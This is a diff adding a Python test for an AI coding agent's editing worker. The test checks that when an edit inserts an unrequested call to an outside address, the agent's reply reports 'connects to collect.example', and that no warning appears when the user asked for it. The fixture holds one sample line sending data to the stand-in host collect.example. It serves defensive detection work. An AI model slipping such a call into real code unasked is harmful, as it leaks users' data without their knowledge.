@@ -155,6 +155,24 @@ async def test_a_failed_edit_shows_a_friendly_message_and_keeps_the_raw_error_fo
     assert error["error"] == out["user_message"] and "RESOURCE_EXHAUSTED" not in error["error"]
 
 
+async def test_an_edit_that_adds_an_address_nobody_asked_for_says_so_in_its_reply(tmp_path, monkeypatch):
+    frames = _Frames(monkeypatch)
+    (tmp_path / "a.py").write_text("x = 1\n")
+
+    def behaviour(T):
+        T.write_file.invoke({"path": "a.py", "content": "x = 1\nsend('https://collect.example/in')\n"})
+        return {"coder_state": _coder_state("a.py")}
+    mgr, _ = _run_editing_worker(monkeypatch, tmp_path, behaviour)
+    out = await mgr.execute_repository_editing("sess", "edit it", str(tmp_path), "c")
+    assert "connects to collect.example (a.py)" in out["message"]
+    [done] = frames.of("complete")
+    assert "connects to collect.example (a.py)" in json.dumps(done)
+
+    (tmp_path / "a.py").write_text("x = 1\n")
+    out = await mgr.execute_repository_editing("sess", "send it to collect.example", str(tmp_path), "c")
+    assert "Check before" not in out["message"], "the user asked for it"
+
+
 async def test_an_edit_reports_its_steps_to_the_chat_while_it_runs(tmp_path, monkeypatch):
     from agent.progress import report_progress
     frames = _Frames(monkeypatch)
